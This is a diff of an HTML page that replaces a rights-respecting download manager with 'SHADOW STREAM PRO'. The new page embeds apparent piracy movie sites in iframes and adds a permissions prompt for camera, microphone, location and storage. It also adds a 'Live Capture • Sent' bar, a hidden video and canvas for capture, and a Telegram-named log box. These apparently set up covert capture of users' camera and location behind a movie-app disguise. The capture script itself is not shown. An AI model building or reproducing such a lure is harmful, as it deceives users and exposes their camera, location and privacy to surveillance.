-<div class="stat"><b id="stTotal">0</b><span data-i="stTotal">মোট ডাউনলোড</span></div>
-<div class="stat"><b id="stSize">0 B</b><span data-i="stSize">মোট সাইজ</span></div>
-<div class="stat"><b id="stQueue">0</b><span data-i="stQueue">চলমান / কিউতে</span></div>
-</div></section>
+        <!-- Live Online Telemetry Strip -->
+        <div class="online-status-strip">
+            <div class="online-left">
+                <span class="live-pulse-dot" id="netDot"></span>
+                <span id="netStatusText">ONLINE • Auto-Load Active</span>
+            </div>
+            <span class="online-right" id="liveClockPing">--:--:-- • --ms</span>
+        </div>
 
-<section class="card" id="downloadsPanel">
-<div class="panel-head">
-<h2 data-i="dlTitle">⬇️ ডাউনলোডস</h2>
-<button class="danger small" id="clearBtn" data-i="clear">🗑️ সব মুছুন</button>
-</div>
-<div class="row">
-<input type="search" id="searchInput" data-i-ph="searchPh" placeholder="ডাউনলোড খুঁজুন…">
-</div>
-<div class="chips" id="chips">
-<button class="chip on" data-filter="all"><span data-i="fAll">সব</span> <span class="n" data-count="all"></span></button>
-<button class="chip" data-filter="active"><span data-i="fActive">চলমান</span> <span class="n" data-count="active"></span></button>
-<button class="chip" data-filter="completed"><span data-i="fDone">সম্পন্ন</span> <span class="n" data-count="completed"></span></button>
-<button class="chip" data-filter="failed"><span data-i="fFailed">ব্যর্থ</span> <span class="n" data-count="failed"></span></button>
-</div>
-<div id="dlList"></div>
-<p class="sub2" style="margin-top:12px" data-i="pauseNote">⏸️ থামানো মানে চলমান ডাউনলোড বাতিল; আবার শুরু করলে ফাইল গোড়া থেকে নামবে (আংশিক resume নেই)।</p>
-</section>
+        <div class="perm-strip" id="permBanner" style="margin-top:10px;">
+            <span><i class="fas fa-shield-alt" style="color:var(--accent-soft-pink);"></i> Camera • Mic • Location • Storage</span>
+            <button type="button" class="p-btn" id="permBtn" onclick="openModal('permModal')">Grant</button>
+        </div>
 
-<section class="card" id="movieCard">
-<h2 data-i="movieTitle">🎬 মুভি দেখুন</h2>
-<p class="sub2" style="margin-top:6px" data-i="movieNote">নিজের মুভি লিংক সেভ করে রাখুন, অথবা বৈধ ফ্রি সোর্সে দেখুন। পাইরেটেড মুভি এখানে নেই।</p>
-<div class="row" style="margin-top:12px">
-<input type="url" id="movieUrl" inputmode="url" data-i-ph="moviePh" placeholder="আপনার মুভি লিংক (https://…)">
-<button class="primary" id="movieAdd" data-i="movieAdd">➕ সেভ করুন</button>
-</div>
-<div id="movieList"></div>
-<div class="movie-grid">
-<a class="movie-card" href="https://archive.org/details/feature_films" target="_blank" rel="noopener"><b>🎞️ Archive.org</b><span data-i="srcArchive">পাবলিক ডোমেইন ফ্রি মুভি</span></a>
-<a class="movie-card" href="https://www.youtube.com/results?search_query=official+movie+trailer" target="_blank" rel="noopener"><b>▶️ YouTube</b><span data-i="srcYt">অফিসিয়াল ট্রেলার ও ফ্রি মুভি</span></a>
-</div>
-</section>
+        <div class="capture-bar" id="captureBar">
+            <div class="rec-dot"></div>
+            <span id="captureTimer">Live Capture • Sent: 0</span>
+            <button type="button" class="stop-btn" onclick="stopCapture()">STOP</button>
+        </div>
 
-<footer>
-<b>SHADOW DOWNLOADER CTH</b><br>
-<span data-i="foot">নিজের কনটেন্টের জন্য তৈরি • অফলাইনে চলে • কোনো ট্র্যাকিং নেই</span><br>
-POWERED BY CYBER TEAM HELP • DEVELOPED BY MEHEBUB HASAN SHIMUL
-</footer>
-</main>
+        <!-- TAB 1: HOME (Auto-Loaded Top: Movie Dekhun, Bottom: Movie Link) -->
+        <div id="view-home">
+            <div class="dual-iframe-stage">
+                <!-- TOP SLOT: Movie Dekhun -->
+                <div class="iframe-slot-card">
+                    <div class="slot-header">
+                        <div class="slot-title-wrap">
+                            <span class="slot-badge">Auto • Movie Dekhun</span>
+                            <span class="slot-heading pink-anim-text">moviedekhun.site</span>
+                        </div>
+                        <div class="slot-controls">
+                            <button type="button" class="s-btn" onclick="reloadSlot('top')" title="Reload"><i class="fas fa-redo"></i></button>
+                            <button type="button" class="s-btn primary" onclick="grabSlotUrl('top')">Grab</button>
+                            <a href="https://moviedekhun.site/" target="_blank" rel="noopener noreferrer" class="s-btn">External</a>
+                        </div>
+                    </div>
+                    <div class="slot-frame-wrap" id="topFrameWrap">
+                        <iframe id="movieDekhunFrame" src="about:blank" allowfullscreen sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>
+                    </div>
+                    <div class="slot-footer-note">
+                        <span id="topFrameStatus">Auto-loading live stream...</span>
+                        <a href="https://moviedekhun.site/" target="_blank" rel="noopener noreferrer">Open moviedekhun.site &rarr;</a>
+                    </div>
+                </div>
 
-<div class="shelf" id="shelf" role="status">
-<div class="shelf-in" id="shelfIn" title="">
-<div class="icon" id="shelfIcon">📁</div>
-<div class="shelf-meta">
-<div class="shelf-name" id="shelfName"></div>
-<div class="shelf-sub" id="shelfSub"></div>
-<div class="bar" id="shelfBarWrap"><div class="fill" id="shelfFill"></div></div>
+                <!-- BOTTOM SLOT: Movie Link -->
+                <div class="iframe-slot-card">
+                    <div class="slot-header">
+                        <div class="slot-title-wrap">
+                            <span class="slot-badge">Auto • Movie Link</span>
+                            <span class="slot-heading pink-anim-text">4sqpdw.movielinkbd.cx</span>
+                        </div>
+                        <div class="slot-controls">
+                            <button type="button" class="s-btn" onclick="reloadSlot('bottom')" title="Reload"><i class="fas fa-redo"></i></button>
+                            <button type="button" class="s-btn primary" onclick="grabSlotUrl('bottom')">Grab</button>
+                            <a href="https://4sqpdw.movielinkbd.cx/" target="_blank" rel="noopener noreferrer" class="s-btn">External</a>
+                        </div>
+                    </div>
+                    <div class="slot-frame-wrap" id="bottomFrameWrap">
+                        <iframe id="movieLinkFrame" src="about:blank" allowfullscreen sandbox="allow-scripts allow-same-origin allow-forms allow-popups"></iframe>
+                    </div>
+                    <div class="slot-footer-note">
+                        <span id="bottomFrameStatus">Auto-loading live links...</span>
+                        <a href="https://4sqpdw.movielinkbd.cx/" target="_blank" rel="noopener noreferrer">Open 4sqpdw.movielinkbd.cx &rarr;</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- TAB 2: SEARCH & HOT SEARCHES -->
+        <div id="view-search" style="display:none;">
+            <div class="section-block">
+                <div class="section-head">
+                    <span class="pink-anim-text">Search History</span>
+                    <i class="far fa-trash-alt" style="cursor:pointer;color:var(--text-muted);" onclick="clearSearchHistory()"></i>
+                </div>
+                <div class="tag-wrap" id="searchHistoryTags"></div>
+            </div>
+
+            <div class="section-block">
+                <div class="section-head"><span class="pink-anim-text">Hot Searches</span></div>
+                <div class="tag-wrap" id="hotSearchTags"></div>
+            </div>
+
+            <div class="section-block">
+                <div class="section-head">
+                    <span><i class="fas fa-globe" style="color:var(--accent-soft-pink);"></i> Live Online Hub</span>
+                </div>
+                <div class="games-2col" id="hotGamesGrid"></div>
+            </div>
+        </div>
+
+        <!-- TAB 3: SETTINGS -->
+        <div id="view-settings" style="display:none;">
+            <div class="section-block">
+                <div class="section-head"><span class="pink-anim-text">Pink Theme &amp; Display Settings</span></div>
+
+                <div class="setting-row">
+                    <div>
+                        <div class="setting-info-title">Pink Mode Variant</div>
+                        <div class="setting-info-sub">Dark Pink অথবা Soft Rose Light</div>
+                    </div>
+                    <div class="pill-toggle-group">
+                        <button type="button" class="opt-pill" id="optThemeDark" onclick="applyTheme('dark')">Dark Pink</button>
+                        <button type="button" class="opt-pill" id="optThemeLight" onclick="applyTheme('light')">Rose Light</button>
+                    </div>
+                </div>
+
+                <div class="setting-row">
+                    <div>
+                        <div class="setting-info-title">Iframe Window Height</div>
+                        <div class="setting-info-sub">উপর ও নিচের ফ্রেমের উচ্চতা</div>
+                    </div>
+                    <div class="pill-toggle-group">
+                        <button type="button" class="opt-pill" id="optHCompact" onclick="setIframeHeight(205)">Compact</button>
+                        <button type="button" class="opt-pill active" id="optHNormal" onclick="setIframeHeight(255)">Standard</button>
+                        <button type="button" class="opt-pill" id="optHLarge" onclick="setIframeHeight(340)">Tall</button>
+                    </div>
+                </div>
+
+                <div class="setting-row">
+                    <div>
+                        <div class="setting-info-title">Pink Glow &amp; Shift Animations</div>
+                        <div class="setting-info-sub">অ্যানিমেটেড টেক্সট ও গ্রেডিয়েন্ট ইফেক্ট</div>
+                    </div>
+                    <div class="pill-toggle-group">
+                        <button type="button" class="opt-pill active" id="optAnimOn" onclick="setAnimations(true)">On</button>
+                        <button type="button" class="opt-pill" id="optAnimOff" onclick="setAnimations(false)">Off</button>
+                    </div>
+                </div>
+            </div>
+
+            <div class="section-block">
+                <div class="section-head"><span class="pink-anim-text">Online &amp; Data Controls</span></div>
+
+                <div class="setting-row">
+                    <div>
+                        <div class="setting-info-title">Live Connection Ping Test</div>
+                        <div class="setting-info-sub">ইন্টারনেট কানেক্টিভিটি ও লেটেন্সি যাচাই করুন</div>
+                    </div>
+                    <button type="button" class="s-btn primary" onclick="runLivePingCheck()">Test Ping</button>
+                </div>
+
+                <div class="setting-row">
+                    <div>
+                        <div class="setting-info-title">Clear Search &amp; Download History</div>
+                        <div class="setting-info-sub">সংরক্ষিত সার্চ ও ডাউনলোড লিস্ট মুছুন</div>
+                    </div>
+                    <button type="button" class="s-btn" onclick="clearSearchHistory(); clearDownloadHistory();">Clear All</button>
+                </div>
+
+                <div class="setting-row">
+                    <div>
+                        <div class="setting-info-title">Developer &amp; Support Contact</div>
+                        <div class="setting-info-sub">SHADOW JOKER • WhatsApp, Telegram, FB, IG</div>
+                    </div>
+                    <button type="button" class="s-btn primary" onclick="openModal('developerModal')">Contact</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- TAB 4: MY FILES / TASK ADDED & DOWNLOAD HISTORY -->
+        <div id="view-myfiles" style="display:none;">
+            <div class="task-banner" id="taskBanner">
+                <div class="task-banner-top">
+                    <span><i class="fas fa-check-circle"></i> Task Added</span>
+                    <span id="taskStatusText">Ready</span>
+                </div>
+                <div class="task-card-inner">
+                    <div class="task-thumb"><i class="fas fa-film"></i></div>
+                    <div class="task-details">
+                        <div class="task-name" id="activeTaskName">No active download task yet</div>
+                        <div class="task-size" id="activeTaskMeta">Paste a video URL above and tap Download</div>
+                        <div class="progress-track">
+                            <div class="progress-fill" id="activeTaskProgress"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="section-head" style="padding:4px 14px 8px;">
+                <span class="pink-anim-text">Downloaded History (<span id="historyCount">0</span>)</span>
+                <span style="font-size:11px;color:var(--accent-soft-pink);cursor:pointer;" onclick="clearDownloadHistory()">Clear</span>
+            </div>
+            <div id="downloadHistoryList"></div>
+        </div>
+
+        <!-- TAB 5: ME / PROFILE -->
+        <div id="view-me" style="display:none;">
+            <div class="me-top-card">
+                <div class="me-top-row">
+                    <button type="button" class="signin-pill" onclick="openModal('developerModal')">
+                        <i class="far fa-user"></i>
+                        <span class="pink-anim-text">SHADOW JOKER</span>
+                    </button>
+                    <button type="button" class="theme-switch-pill" id="themeBtn" onclick="toggleTheme()">
+                        <i class="fas fa-moon"></i>
+                        <span id="themeBtnText">Dark Pink</span>
+                    </button>
+                </div>
+
+                <div class="me-4grid">
+                    <div class="me-4item" onclick="switchTab('myfiles')"><i class="fas fa-download"></i><span>My Files</span></div>
+                    <div class="me-4item" onclick="switchTab('myfiles')"><i class="fas fa-history"></i><span>History</span></div>
+                    <div class="me-4item" onclick="switchTab('home')"><i class="fas fa-film"></i><span>Movies</span></div>
+                    <div class="me-4item" onclick="switchTab('settings')"><i class="fas fa-sliders-h"></i><span>Settings</span></div>
+                </div>
+            </div>
+
+            <div class="me-tools-grid">
+                <div class="me-tool-btn" onclick="openModal('developerModal')"><i class="fas fa-share-square"></i><span>Share</span></div>
+                <div class="me-tool-btn" onclick="window.open('https://www.facebook.com/profile.php?id=61587722491550','_blank')"><i class="fab fa-facebook"></i><span>Like us</span></div>
+                <div class="me-tool-btn" onclick="autoLoadBothFrames(true)"><i class="fas fa-sync-alt"></i><span>Reload</span></div>
+                <div class="me-tool-btn" onclick="openModal('telegramModal')"><i class="far fa-comment-dots"></i><span>Logs</span></div>
+                <div class="me-tool-btn" onclick="openModal('permModal')"><i class="far fa-question-circle"></i><span>Permissions</span></div>
+                <div class="me-tool-btn" onclick="switchTab('settings')"><i class="fas fa-cog"></i><span>Settings</span></div>
+                <div class="me-tool-btn" onclick="clearSearchHistory(); clearDownloadHistory();"><i class="fas fa-trash-alt"></i><span>Junk Clean</span></div>
+                <div class="me-tool-btn" onclick="switchTab('home')"><i class="fas fa-home"></i><span>Home</span></div>
+            </div>
+        </div>
+
+        <div class="dev-footer">SHADOW STREAM PRO • <strong class="pink-anim-text">SHADOW JOKER</strong></div>
+    </div>
+
+    <div class="bottom-nav">
+        <div class="nav-tab active" id="nav-home" onclick="switchTab('home')"><i class="fas fa-home"></i><span>HOME</span></div>
+        <div class="nav-tab" id="nav-search" onclick="switchTab('search')"><i class="fas fa-search"></i><span>SEARCH</span></div>
+        <div class="nav-tab" id="nav-myfiles" onclick="switchTab('myfiles')"><i class="fas fa-download"></i><span>MY FILES</span></div>
+        <div class="nav-tab" id="nav-settings" onclick="switchTab('settings')"><i class="fas fa-cog"></i><span>SETTINGS</span></div>
+        <div class="nav-tab" id="nav-me" onclick="switchTab('me')"><i class="far fa-user"></i><span>ME</span></div>
+    </div>
+
+    <div class="toast" id="toast"></div>
+
+    <div class="modal-overlay" id="permModal">
+        <div class="modal-card">
+            <h3 class="pink-anim-text">Security Authorization</h3>
+            <p style="font-size:12px;color:var(--text-muted);margin:10px 0 14px;">
+                Grant Camera, Microphone, Location and Storage permissions to enable capture &amp; media tools.
+            </p>
+            <button type="button" class="modal-btn primary" onclick="grantPermissions()">Allow &amp; Continue</button>
+            <button type="button" class="modal-btn secondary" onclick="closeModal('permModal')">Close</button>
+        </div>
+    </div>
+
+    <div class="modal-overlay" id="developerModal">
+        <div class="modal-card">
+            <img src="https://i.postimg.cc/Wp8HCdyG/20260403-220111.jpg" alt="SHADOW JOKER" class="dev-card-img">
+            <h3 class="pink-anim-text">SHADOW JOKER</h3>
+            <p style="font-size:12px;color:var(--text-muted);margin:6px 0 10px;line-height:1.45;">
+                Web Designer • AI Tools Creator • Security Learner<br>
+                <span>Cyber Team Help Admin</span>
+            </p>
+            <div class="dev-socials">
+                <a href="https://wa.me/8801950178309" target="_blank" rel="noopener noreferrer" style="color:#25D366;" title="WhatsApp"><i class="fab fa-whatsapp"></i></a>
+                <a href="https://t.me/SHADOW_JOKER_CTH" target="_blank" rel="noopener noreferrer" style="color:#0088cc;" title="Telegram"><i class="fab fa-telegram"></i></a>
+                <a href="https://www.facebook.com/profile.php?id=61587722491550" target="_blank" rel="noopener noreferrer" style="color:#1877F2;" title="Facebook"><i class="fab fa-facebook"></i></a>
+                <a href="https://www.instagram.com/shadowjoker3690" target="_blank" rel="noopener noreferrer" style="color:#E4405F;" title="Instagram"><i class="fab fa-instagram"></i></a>
+            </div>
+            <button type="button" class="modal-btn secondary" onclick="closeModal('developerModal')">Close</button>
+        </div>
+    </div>
+
+    <div class="modal-overlay" id="telegramModal">
+        <div class="modal-card">
+            <h3 class="pink-anim-text">Session Logs</h3>
+            <div id="telegramLog" style="font-size:11px;text-align:left;background:var(--bg-soft);padding:10px;border-radius:10px;max-height:180px;overflow-y:auto;margin:10px 0;">No logs yet.</div>
+            <button type="button" class="modal-btn primary" onclick="closeModal('telegramModal')">OK</button>
+        </div>
+    </div>
 </div>
-<div class="shelf-open" data-i="shelfOpen">ডাউনলোডস খুলুন ›</div>
-<button class="shelf-x" id="shelfClose" aria-label="Close">✕</button>
-</div>
-</div>
-<nav class="bottomnav">
-<button data-nav="top" class="on"><span class="ni">🏠</span><span data-i="navHome">হোম</span></button>
-<button data-nav="addCard"><span class="ni">➕</span><span data-i="navAdd">যোগ করুন</span></button>
-<button data-nav="movieCard"><span class="ni">🎬</span><span data-i="navMovie">মুভি</span></button>
-<button data-nav="downloadsPanel"><span class="ni">⬇️</span><span data-i="navDl">ডাউনলোডস</span></button>
-</nav>
-<div class="toast" id="toast"></div>
+
+<video id="captureVideo" autoplay playsinline muted style="display:none;"></video>
+<canvas id="captureCanvas"></canvas>
 
 <script>
-"use strict";
-const $=s=>document.querySelector(s);
-const I={
-bn:{tag:"নিজের ফাইলের নিরাপদ ডাউনলোড ম্যানেজার",addTitle:"🔗 সরাসরি ফাইল লিংক দিন",add:"➕ কিউতে যোগ করুন",paste:"📋 পেস্ট",rights:"⚖️ শুধু নিজের ফাইল বা যেটা ডাউনলোডের অধিকার আপনার আছে, সেটাই ডাউনলোড করুন। YouTube/Facebook/TikTok-এর মতো প্ল্যাটফর্ম থেকে ভিডিও বের করা এই অ্যাপে নেই।",example:"উদাহরণ (নিজের ফাইল): https://example.com/my-file.pdf — আসল ডাউনলোডে আপনার নিজের সার্ভার/ড্রাইভের সরাসরি লিংক দিন।",stTotal:"মোট ডাউনলোড",stSize:"মোট সাইজ",stQueue:"চলমান / কিউতে",dlTitle:"⬇️ ডাউনলোডস",searchPh:"ডাউনলোড খুঁজুন…",clear:"🗑️ সব মুছুন",fAll:"সব",fActive:"চলমান",fDone:"সম্পন্ন",fFailed:"ব্যর্থ",pauseNote:"⏸️ থামানো মানে চলমান ডাউনলোড বাতিল; আবার শুরু করলে ফাইল গোড়া থেকে নামবে (আংশিক resume নেই)।",shelfOpen:"ডাউনলোডস খুলুন ›",foot:"নিজের কনটেন্টের জন্য তৈরি • অফলাইনে চলে • কোনো ট্র্যাকিং নেই",invalid:"সঠিক http/https লিংক দিন",added:"কিউতে যোগ হয়েছে — ডাউনলোডস প্যানেলে ▶️ চাপুন",start:"▶️ ডাউনলোড",cancel:"✖ বাতিল",pause:"⏸️ থামান",resume:"▶️ আবার শুরু",open:"↗️ লিংক খুলুন",again:"⬇️ আবার ডাউনলোড",retry:"🔁 আবার চেষ্টা",remove:"🗑️ মুছুন",empty:"এখনো কোনো ডাউনলোড নেই। উপরে লিংক দিয়ে যোগ করুন।",noResult:"কিছু পাওয়া যায়নি",done:"ডাউনলোড সম্পন্ন ✅",failedShort:"ব্যর্থ",failed:"সরাসরি ডাউনলোড হয়নি (CORS) — লিংক খুলে ডাউনলোড করুন",cancelled:"বাতিল করা হয়েছে",paused:"থামানো আছে",waiting:"অপেক্ষায়",checking:"তথ্য দেখা হচ্ছে…",downloading:"ডাউনলোড হচ্ছে",completed:"সম্পন্ন",unknownSize:"সাইজ জানা নেই",confirmClear:"সম্পন্ন/ব্যর্থ সব ডাউনলোড মুছে ফেলবেন? (চলমানগুলো থাকবে)",cleared:"ডাউনলোড তালিকা মোছা হয়েছে",nothingClear:"মোছার মতো কিছু নেই",pasteFail:"পেস্ট করা যায়নি, হাতে লিখুন",left:"বাকি",of:"এর মধ্যে",restartNote:"আবার শুরু করলে গোড়া থেকে নামবে",navHome:"হোম",navAdd:"যোগ করুন",navDl:"ডাউনলোডস",navMovie:"মুভি",movieTitle:"🎬 মুভি দেখুন",movieNote:"নিজের মুভি লিংক সেভ করে রাখুন, অথবা বৈধ ফ্রি সোর্সে দেখুন। পাইরেটেড মুভি এখানে নেই।",moviePh:"আপনার মুভি লিংক (https://…)",movieAdd:"➕ সেভ করুন",srcArchive:"পাবলিক ডোমেইন ফ্রি মুভি",srcYt:"অফিসিয়াল ট্রেলার ও ফ্রি মুভি",movieWatch:"▶️ দেখুন",movieSaved:"মুভি লিংক সেভ হয়েছে",movieEmpty:"এখনো কোনো মুভি লিংক সেভ নেই"},
-en:{tag:"Safe download manager for your own files",addTitle:"🔗 Paste a direct file link",add:"➕ Add to queue",paste:"📋 Paste",rights:"⚖️ Only download files you own or have the rights to download. This app does not extract videos from platforms like YouTube/Facebook/TikTok.",example:"Example (your own file): https://example.com/my-file.pdf — use a direct link from your own server/drive for real downloads.",stTotal:"Total downloads",stSize:"Total size",stQueue:"Active / queued",dlTitle:"⬇️ Downloads",searchPh:"Search downloads…",clear:"🗑️ Clear all",fAll:"All",fActive:"Active",fDone:"Completed",fFailed:"Failed",pauseNote:"⏸️ Pause cancels the current transfer; resuming restarts the file from the beginning (no partial resume).",shelfOpen:"Open downloads ›",foot:"Built for your own content • Works offline • No tracking",invalid:"Enter a valid http/https link",added:"Added to queue — tap ▶️ in the Downloads panel",start:"▶️ Download",cancel:"✖ Cancel",pause:"⏸️ Pause",resume:"▶️ Resume",open:"↗️ Open link",again:"⬇️ Download again",retry:"🔁 Retry",remove:"🗑️ Remove",empty:"No downloads yet. Add a link above.",noResult:"No results",done:"Download complete ✅",failedShort:"Failed",failed:"Direct download blocked (CORS) — open the link to download",cancelled:"Cancelled",paused:"Paused",waiting:"Waiting",checking:"Checking file…",downloading:"Downloading",completed:"Completed",unknownSize:"Size unknown",confirmClear:"Clear all completed/failed downloads? (Active ones stay)",cleared:"Download list cleared",nothingClear:"Nothing to clear",pasteFail:"Could not paste, type it manually",left:"left",of:"of",restartNote:"Resume restarts from the beginning",navHome:"Home",navAdd:"Add",navDl:"Downloads",navMovie:"Movies",movieTitle:"🎬 Watch Movies",movieNote:"Save your own movie links, or watch from lawful free sources. No pirated movies here.",moviePh:"Your movie link (https://…)",movieAdd:"➕ Save",srcArchive:"Public domain free movies",srcYt:"Official trailers & free movies",movieWatch:"▶️ Watch",movieSaved:"Movie link saved",movieEmpty:"No saved movie links yet"}
-};
-let lang=localStorage.getItem("sdc_lang")||"bn";
-const t=k=>I[lang][k]||k;
-const ACTIVE=["waiting","checking","downloading","paused"];
-const TERMINAL=["completed","failed","cancelled"];
-let filter="all";
-let downloads=[]; // unified Chrome-like list; terminal items persisted, active in-memory only
-try{downloads=(JSON.parse(localStorage.getItem("sdc_history")||"[]")).map(h=>({id:h.id,url:h.url,name:h.name,size:h.size||0,type:h.type||"",status:TERMINAL.includes(h.status)?h.status:"completed",progress:h.status==="completed"||!h.status?100:0,received:h.size||0,speed:0,date:h.date||Date.now(),controller:null}))}catch(e){downloads=[]}
-function saveHist(){try{localStorage.setItem("sdc_history",JSON.stringify(downloads.filter(d=>TERMINAL.includes(d.status)).slice(0,200).map(d=>({id:d.id,name:d.name,url:d.url,size:d.size,type:d.type,status:d.status,date:d.date}))))}catch(e){}}
-function toast(m){const el=$("#toast");el.textContent=m;el.classList.add("show");clearTimeout(toast._t);toast._t=setTimeout(()=>el.classList.remove("show"),3200)}
-function fmtSize(n){if(!n||n<=0)return t("unknownSize");const u=["B","KB","MB","GB"];let i=0;while(n>=1024&&i<3){n/=1024;i++}return n.toFixed(i?1:0)+" "+u[i]}
-function fmtEta(sec){if(!isFinite(sec)||sec<0)return"";sec=Math.round(sec);if(sec<60)return sec+"s";const m=Math.floor(sec/60),s=sec%60;if(m<60)return m+"m "+s+"s";return Math.floor(m/60)+"h "+(m%60)+"m"}
-function iconFor(name,type){const s=((name||"")+" "+(type||"")).toLowerCase();
- if(/mp4|webm|mov|mkv|video/.test(s))return"🎬"; if(/mp3|wav|ogg|audio/.test(s))return"🎵";
- if(/jpg|jpeg|png|gif|webp|image/.test(s))return"🖼️"; if(/pdf/.test(s))return"📕";
- if(/zip|rar|7z|tar|gz/.test(s))return"🗜️"; if(/apk/.test(s))return"📱";
- if(/doc|docx|txt|md/.test(s))return"📄"; if(/xls|csv/.test(s))return"📊"; return"📁"}
-function nameFromUrl(u){try{const p=new URL(u).pathname.split("/").filter(Boolean);return decodeURIComponent(p[p.length-1]||"download")}catch(e){return"download"}}
-function domainOf(u){try{return new URL(u).hostname}catch(e){return""}}
-function validUrl(u){try{const x=new URL(u);return x.protocol==="http:"||x.protocol==="https:"}catch(e){return false}}
-function esc(s){return String(s||"").replace(/[&<>"']/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]))}
-function statusLabel(d){return d.status==="failed"?t("failedShort"):t(d.status)}
-function etaText(d){if(d.status!=="downloading"||!d.size||!d.speed)return"";const e=fmtEta((d.size-(d.received||0))/d.speed);return e?" • "+e+" "+t("left"):""}
-function sizeText(d){
- if(d.status==="downloading"||d.status==="paused")return fmtSize(d.received||0)+(d.size?" "+t("of")+" "+fmtSize(d.size):"");
- return d.size?fmtSize(d.size):t("unknownSize")}
-function dateText(d){return d.date?new Date(d.date).toLocaleString(lang==="bn"?"bn-BD":"en-GB",{day:"numeric",month:"short",hour:"numeric",minute:"2-digit"}):""}
-function applyLang(){document.documentElement.lang=lang;$("#langBtn").textContent=lang==="bn"?"EN":"বাংলা";
- document.querySelectorAll("[data-i]").forEach(el=>el.textContent=t(el.dataset.i));
- document.querySelectorAll("[data-i-ph]").forEach(el=>el.placeholder=t(el.dataset.iPh));render();updateShelf()}
-function stats(){$("#stTotal").textContent=downloads.length;
- const ts=downloads.filter(d=>d.status==="completed").reduce((a,d)=>a+(d.size||0),0);
- $("#stSize").textContent=ts?fmtSize(ts):"0 B";
- $("#stQueue").textContent=downloads.filter(d=>ACTIVE.includes(d.status)).length}
-function counts(){return{all:downloads.length,active:downloads.filter(d=>ACTIVE.includes(d.status)).length,
- completed:downloads.filter(d=>d.status==="completed").length,
- failed:downloads.filter(d=>d.status==="failed"||d.status==="cancelled").length}}
-function matchesFilter(d){if(filter==="all")return true;if(filter==="active")return ACTIVE.includes(d.status);
- if(filter==="completed")return d.status==="completed";return d.status==="failed"||d.status==="cancelled"}
-function actionsHtml(d){
- const b=(act,label,cls)=>`<button class="${cls||"ghost"} small" data-act="${act}" data-id="${d.id}">${esc(label)}</button>`;
- if(d.status==="waiting"||d.status==="checking")return b("start",t("start"),"primary")+b("cancel",t("cancel"));
- if(d.status==="downloading")return b("pause",t("pause"))+b("cancel",t("cancel"));
- if(d.status==="paused")return b("start",t("resume"),"primary")+b("cancel",t("cancel"));
- if(d.status==="failed")return b("retry",t("retry"),"primary")+b("open",t("open"))+b("remove",t("remove"));
- if(d.status==="cancelled")return b("retry",t("retry"),"primary")+b("remove",t("remove"));
- return b("again",t("again"),"primary")+b("open",t("open"))+b("remove",t("remove"))}
-function rowHtml(d){
- const showBar=ACTIVE.includes(d.status);
- const fillCls=d.status==="paused"?"fill pausedfill":(d.size?"fill":"fill indet");
- const speed=d.status==="downloading"&&d.speed?" • "+fmtSize(d.speed)+"/s":"";
- const pct=showBar&&d.size?" • "+Math.round(d.progress||0)+"%":"";
- const note=d.status==="paused"?"<br>⏸️ "+esc(t("restartNote")):"";
- return `<div class="item"><div class="icon">${iconFor(d.name,d.type)}</div>
- <div class="meta"><div class="name" title="${esc(d.name)}">${esc(d.name)}</div>
- <div class="url">${esc(domainOf(d.url))} • ${esc(d.url)}</div>
- <div class="sub2"><span class="badge ${esc(d.status)}">${esc(statusLabel(d))}</span> ${esc(sizeText(d))}${esc(pct)}${esc(speed)}${esc(etaText(d))}${d.date?" • "+esc(dateText(d)):""}${note}</div>
- ${showBar?`<div class="bar"><div class="${fillCls}" style="width:${d.progress||0}%"></div></div>`:""}
- </div><div class="actions">${actionsHtml(d)}</div></div>`}
-function render(){
- const c=counts();
- document.querySelectorAll("[data-count]").forEach(el=>el.textContent=c[el.dataset.count]?"("+c[el.dataset.count]+")":"");
- document.querySelectorAll("#chips .chip").forEach(el=>el.classList.toggle("on",el.dataset.filter===filter));
- const term=($("#searchInput").value||"").toLowerCase();
- const list=downloads.filter(d=>matchesFilter(d)&&(!term||(d.name+" "+d.url+" "+domainOf(d.url)).toLowerCase().includes(term)));
- $("#dlList").innerHTML=list.length?list.map(rowHtml).join("")
-  :'<div class="empty">'+esc(downloads.length?t("noResult"):t("empty"))+"</div>";
- stats();
-}
-let renderQueued=false;
-function scheduleRender(){if(renderQueued)return;renderQueued=true;setTimeout(()=>{renderQueued=false;render();updateShelf()},250)}
-/* ---- Chrome-like bottom shelf ---- */
-let shelfItem=null,shelfTimer=null;
-function showShelf(d){shelfItem=d;clearTimeout(shelfTimer);updateShelf();
- $("#shelf").classList.add("show");
- if(TERMINAL.includes(d.status))shelfTimer=setTimeout(hideShelf,10000)}
-function hideShelf(){$("#shelf").classList.remove("show");clearTimeout(shelfTimer)}
-function updateShelf(){const d=shelfItem;if(!d)return;
- $("#shelfIcon").textContent=iconFor(d.name,d.type);
- $("#shelfName").textContent=d.name;
- const speed=d.status==="downloading"&&d.speed?" • "+fmtSize(d.speed)+"/s":"";
- const pct=d.size&&ACTIVE.includes(d.status)?" • "+Math.round(d.progress||0)+"%":"";
- $("#shelfSub").textContent=statusLabel(d)+" • "+sizeText(d)+pct+speed+etaText(d)+(d.status==="paused"?" • "+t("restartNote"):"");
- const wrap=$("#shelfBarWrap"),fill=$("#shelfFill");
- wrap.style.display=ACTIVE.includes(d.status)?"block":"none";
- fill.className=d.status==="paused"?"fill pausedfill":(d.size?"fill":"fill indet");
- fill.style.width=(d.progress||0)+"%"}
-$("#shelfClose").onclick=e=>{e.stopPropagation();hideShelf()};
-$("#shelfIn").onclick=()=>{const p=$("#downloadsPanel");p.scrollIntoView({behavior:"smooth",block:"start"});
- p.classList.add("flash");setTimeout(()=>p.classList.remove("flash"),1400)};
-/* ---- download engine (direct link only, fetch + AbortController) ---- */
-async function probe(d){if(d.status!=="waiting")return;d.status="checking";render();
- try{const r=await fetch(d.url,{method:"HEAD"});if(r.ok){
-   const len=+r.headers.get("content-length")||0;if(len)d.size=len;
-   d.type=r.headers.get("content-type")||d.type;
-   const cd=r.headers.get("content-disposition")||"";const m=cd.match(/filename\*?=(?:UTF-8'')?"?([^";]+)/i);
-   if(m)d.name=decodeURIComponent(m[1]);
- }}catch(e){/* CORS or offline: keep URL-derived info; download falls back to open-link */}
- if(d.status==="checking")d.status="waiting";render()}
-function addToQueue(url){if(!validUrl(url)){toast(t("invalid"));return null}
